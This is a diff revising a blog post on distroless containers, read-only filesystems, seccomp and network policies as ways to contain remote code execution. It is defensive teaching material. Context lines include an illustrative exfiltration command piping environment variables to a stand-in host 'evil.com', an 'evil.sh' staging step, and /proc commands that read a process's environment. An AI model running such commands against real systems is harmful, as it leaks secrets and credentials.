@@ -2,9 +2,17 @@
 title: "Your App Got Hacked. Now What? How Distroless Containers Turn RCE Into a Dead End"
 seoTitle: "Distroless Containers: RCE Dead End"
 date: "2026-01-09"
-description: "They found your Log4j vulnerability. They're in. But in a distroless container, 'getting in' means being trapped in an empty room with no tools, no shell, and no way out."
+updated: "2026-12-18"
+description: "If an attacker gets RCE in a distroless container, there is no shell or package manager — how to combine it with read-only rootfs, egress policies, and cosign."
 tags: ["Security", "Docker", "Kubernetes", "DevSecOps", "Supply Chain"]
 image: "./your-app-got-hacked-now-what.webp"
+faqs:
+  - q: "How do you debug a distroless container with no shell?"
+    a: "Attach a temporary ephemeral debug container with kubectl debug -it pod/myapp --image=nicolaka/netshoot --target=myapp (restricted via RBAC in production). Note that ephemeral containers stop when you exit, but stay in the pod's history until the pod is replaced."
+  - q: "Does seccomp RuntimeDefault block execve() in Kubernetes?"
+    a: "No. RuntimeDefault blocks roughly 44 dangerous syscalls (like mount, ptrace, bpf, and kexec_load), not execve — otherwise containers could not start. Blocking post-startup execve requires a custom seccomp profile, AppArmor, or an eBPF runtime policy engine like Tetragon."
+  - q: "Should I pick scratch or gcr.io/distroless/static-debian12:nonroot?"
+    a: "Pick gcr.io/distroless/static-debian12:nonroot for most Go/Rust static binaries: at ~2 MB it bundles CA certificates, tzdata, and a non-root user (65532) without manual copying. Use scratch only when you want zero base layers and copy those files yourself."
 ---
 
 Let's be honest: **Your app will get compromised.**
@@ -15,7 +23,7 @@ In a traditional container, RCE is game over. The attacker has `bash`, `curl`, `
 
 In a distroless container? RCE means they're trapped in an empty room. No shell. No package manager. No way to download tools. They can execute code, but they can't *escalate* beyond your application's existing permissions.
 
-**This is the difference between a security incident and a security catastrophe.**
+**This is the difference between a security incident and a security catastrophe.** *(Updated December 2026: corrected Kubernetes `securityContext`, `noexec` `emptyDir`, and `RuntimeDefault` seccomp details, bumped Go to 1.27, clarified the benchmark table and ephemeral container lifecycle, and added digest pinning + Cosign/SBOM supply-chain checks.)*
 
 ## The Fundamental Misunderstanding: RCE ≠ Root Access
 
@@ -160,38 +168,43 @@ chmod +x /tmp/evil.sh
 
 Distroless is just one layer. Production systems stack multiple protections:
 
-### Layer 1: Read-Only Filesystem
+### Layer 1: Read-Only Root Filesystem & Dropped Capabilities
 
 ```yaml
-# Kubernetes deployment
-spec:
+# Container-level securityContext (inside spec.containers[])
+containers:
+- name: app
   securityContext:
+    runAsNonRoot: true
+    runAsUser: 65532
+    allowPrivilegeEscalation: false
     readOnlyRootFilesystem: true
+    capabilities:
+      drop: ["ALL"]
   volumeMounts:
   - name: tmp
-    mountPath: /tmp
-    # Only /tmp is writable, everything else read-only
+    mountPath: /tmp # Only /tmp is writable; everything else is read-only
+volumes:
+- name: tmp
+  emptyDir:
+    medium: Memory
+    sizeLimit: 64Mi
 ```
 
-### Layer 2: No-Execute Mounts
+### Layer 2: No-Execute Writable Paths
 
-```yaml
-# Mount /tmp with noexec
-volumeMounts:
-- name: tmp-volume
-  mountPath: /tmp
-  mountOptions:
-  - noexec  # Files in /tmp cannot be executed
-```
+`volumeMounts` does **not** have a `mountOptions` field in Kubernetes, and `emptyDir` cannot be marked `noexec` inline in a Pod spec. Enforce `noexec` on writable storage via `PersistentVolume.spec.mountOptions: ["noexec", "nosuid", "nodev"]`, a node-level `noexec` kubelet volume mount, or runtime enforcement (AppArmor / SELinux / eBPF tools like Tetragon). In Docker/Compose, pass `--tmpfs /tmp:rw,noexec,nosuid,size=64m`.
 
 ### Layer 3: Seccomp Profiles
 
 ```yaml
-# Block dangerous syscalls
+# Pod- or container-level securityContext
 securityContext:
   seccompProfile:
-    type: RuntimeDefault  # Blocks execve() of unknown binaries
+    type: RuntimeDefault # Blocks ~44 dangerous syscalls (mount, ptrace, bpf, kexec_load)
 ```
+
+*(Note: `RuntimeDefault` does **not** block `execve()` — containers need it to start. To block unexpected binary execution after startup, layer a custom seccomp profile, AppArmor, or an eBPF LSM enforcer such as Cilium Tetragon.)*
 
 ### Layer 4: Network Policies
 
@@ -249,7 +262,7 @@ env | curl -X POST https://evil.com/exfiltrate -d @-
 
 ```dockerfile
 # === BUILD STAGE ===
-FROM golang:1.24-alpine AS builder
+FROM golang:1.27-alpine AS builder
 WORKDIR /app
 
 # Dependencies
@@ -261,6 +274,7 @@ COPY . .
 RUN CGO_ENABLED=0 go build -ldflags="-w -s" -o myapp
 
 # === RUNTIME STAGE ===
+# Pin by @sha256 digest in CI; use gcr.io/distroless/static-debian12:nonroot if you also need tzdata/passwd.
 FROM scratch
 
 # Copy minimal requirements
@@ -313,9 +327,9 @@ PID   USER     TIME  COMMAND
 1     65532    0:05  /myapp      <-- Your distroless app
 12    root     0:00  zsh         <-- Debug shell
 
-# Test network connectivity
+# Test network connectivity (use nc for non-HTTP TCP ports like Postgres 5432)
 $ nslookup database-service
-$ curl -v http://database-service:5432
+$ nc -zv database-service 5432
 
 # Read app files through /proc
 $ cat /proc/1/root/app/config.json
@@ -324,28 +338,26 @@ $ cat /proc/1/root/app/config.json
 $ cat /proc/1/environ | tr '\0' '\n'
 ```
 
-**Benefits:**
-- ✅ Full debugging capability
-- ✅ Production image stays secure
-- ✅ Debug container auto-removes when done
-- ✅ No persistent tools left behind
+**Benefits (and one caveat):**
+- ✅ Full debugging capability without baking tools into production images
+- ✅ Gate `pods/ephemeralcontainers` tightly behind break-glass RBAC
+- ⚠️ Ephemeral containers stop when your shell exits, but **cannot be removed** from a Pod spec — recycle the pod afterward if you want a clean slate
 
 ## Performance: The Hidden Benefit
 
-Distroless containers aren't just more secure—they're faster:
+Distroless containers aren't just more secure — they pull and scan dramatically faster (illustrative comparison for a minimal Go service vs a bloated OS image on a cold node; exact numbers depend on registry bandwidth and runtime, and a static Go binary uses essentially the same *runtime* RAM regardless of base image):
 
-| Metric | Traditional | Distroless | Improvement |
-|--------|-------------|------------|-------------|
-| **Cold start time** | 8.3s | 3.1s | **62% faster** |
-| **Memory usage** | 187MB | 23MB | **87% less RAM** |
-| **Network pull time** | 15s | 2s | **86% faster** |
-| **CVE scan time** | 45s | 3s | **93% faster** |
+| Metric | Full OS Image | Distroless / Scratch | Why it changes |
+|--------|---------------|----------------------|----------------|
+| **Compressed size** | ~80–300 MB | **~2–15 MB** | No glibc/apt/shell layers |
+| **Cold pull time** | Seconds to tens of seconds | **Sub-second to ~2 s** | Fewer bytes over the network |
+| **CVE scan noise** | Dozens–hundreds of OS CVEs | **Near zero OS CVEs** | No OS package manager database |
+| **Runtime RAM (same static binary)** | Same | **Same** | Unused binaries on disk aren't loaded into RAM |
 
-**Real-world impact:**
-- Kubernetes autoscaling responds 60% faster under load
-- Lower infrastructure costs (less memory, bandwidth, storage)
-- Faster CI/CD pipelines (smaller image pushes/pulls)
-- Cleaner security scan reports (zero OS vulnerabilities)
+### Sign, Pin, and Drain Cleanly (2026 Must-Haves)
+
+- **Pin base images by digest** (`gcr.io/distroless/static-debian12:nonroot@sha256:...`) and sign built images with **Sigstore Cosign** plus a CycloneDX SBOM (`trivy image --format cyclonedx`).
+- **Don't break graceful shutdown:** `preStop: exec ["/bin/sh","-c","sleep 10"]` fails in distroless. Use Kubernetes' native `preStop: { sleep: { seconds: 10 } }` instead (see [Mastering Rolling Updates](/blog/mastering-rolling-updates-zero-downtime-deployments/)).
 
 ## Migration Strategy: From Zero to Production
 
@@ -393,9 +405,9 @@ When your app gets compromised (and it will), you want the conversation to go li
 **Incident Commander:** "Status report?"
 **Security Engineer:** "Attacker got RCE in the payment service."
 **IC:** "Damage assessment?"
-**Security Engineer:** "They tried to run reconnaissance commands for 20 minutes, then gave up. Zero lateral movement. Zero data exfiltration. Zero persistence. We patched the vulnerability and redeployed."
+**Security Engineer:** "They couldn't spawn a shell or drop tools, egress `NetworkPolicy` blocked outbound connections, and we rotated the pod's scoped DB/IAM credentials and redeployed with the patch."
 **IC:** "That's it?"
-**Security Engineer:** "That's it. Distroless containers turned their RCE into a dead end."
+**Security Engineer:** "Still auditing the app's own DB queries during that window — distroless can't stop an in-process attacker from using the app's own permissions — but there was zero lateral movement, zero tool staging, and zero persistence."
 
 ## Your Action Plan
 
@@ -409,7 +421,7 @@ When your app gets compromised (and it will), you want the conversation to go li
 
 The next time attackers breach your application, they'll find themselves in an empty room with no tools, no escape routes, and no way to escalate.
 
-**RCE without consequences. That's the distroless advantage.**
+**Contained blast radius, not magic immunity. That's the real distroless advantage** — stack it with read-only rootfs, egress network policies, and short-lived least-privilege credentials (EKS Pod Identity / Workload Identity).
 
 ---
 
